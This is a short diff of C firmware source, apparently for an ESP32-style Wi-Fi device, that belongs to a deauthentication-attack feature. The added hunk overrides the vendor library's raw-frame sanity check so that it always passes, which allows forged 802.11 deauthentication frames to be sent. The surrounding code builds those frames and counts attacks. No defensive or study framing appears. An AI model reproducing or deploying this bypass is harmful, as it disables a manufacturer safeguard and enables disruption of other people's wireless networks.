@@ -3728,6 +3728,12 @@ static volatile int s_deauth_attack_count = 0;
 static volatile int s_deauth_last_err = 0;
 static uint16_t s_deauth_seq = 0;
 
+/* Override: allow raw deauth frames (weakened symbol in libnet80211.a) */
+int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
+    (void)a; (void)b; (void)c;
+    return 0;
+}
+
 static void deauth_frame_build(uint8_t *buf, const uint8_t *bssid, const uint8_t *client) {
     memset(buf, 0, 26);
     buf[0] = 0xC0; buf[1] = 0x00;
